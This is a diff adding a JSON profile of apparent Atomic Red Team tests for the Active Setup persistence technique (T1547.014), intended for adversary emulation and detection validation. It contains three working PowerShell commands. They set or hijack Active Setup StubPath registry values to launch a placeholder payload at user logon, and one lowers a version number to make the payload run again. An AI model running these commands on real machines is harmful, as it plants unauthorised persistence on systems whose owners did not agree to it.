@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1547_014",
+  "name": "T1547.014: Active Setup",
+  "tactical_phase": "Persistence",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1547.014.",
+  "technique_ids": [
+    "T1547.014"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1547.014",
+      "technique_name": "Active Setup",
+      "name": "HKLM - Add atomic_test key to launch executable as part of user setup",
+      "auto_generated_guid": "deff4586-0517-49c2-981d-bbea24d48d71",
+      "executor": "powershell",
+      "command": "New-Item \"HKLM:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\" -Name \"atomic_test\" -Force\nSet-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\atomic_test\" \"(Default)\" \"ART TEST\" -Force\nSet-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\atomic_test\" \"StubPath\" \"#{payload}\" -Force \n& $env:SYSTEMROOT\\system32\\runonce.exe /AlternateShellStartup"
+    },
+    {
+      "technique_id": "T1547.014",
+      "technique_name": "Active Setup",
+      "name": "HKLM - Add malicious StubPath value to existing Active Setup Entry",
+      "auto_generated_guid": "39e417dd-4fed-4d9c-ae3a-ba433b4d0e9a",
+      "executor": "powershell",
+      "command": "Set-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{C9E9A340-D1F1-11D0-821E-444553540600}\" \"StubPath\" \"#{payload}\" -Force\n& $env:SYSTEMROOT\\system32\\runonce.exe /AlternateShellStartup"
+    },
+    {
+      "technique_id": "T1547.014",
+      "technique_name": "Active Setup",
+      "name": "HKLM - re-execute 'Internet Explorer Core Fonts' StubPath payload by decreasing version number",
+      "auto_generated_guid": "04d55cef-f283-40ba-ae2a-316bc3b5e78c",
+      "executor": "powershell",
+      "command": "Set-ItemProperty -Path \"HKCU:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{C9E9A340-D1F1-11D0-821E-444553540600}\" -Name \"Version\" -Value \"0,0,0,0\"\n& $env:SYSTEMROOT\\system32\\runonce.exe /AlternateShellStartup\n"
+    }
+  ]
+}
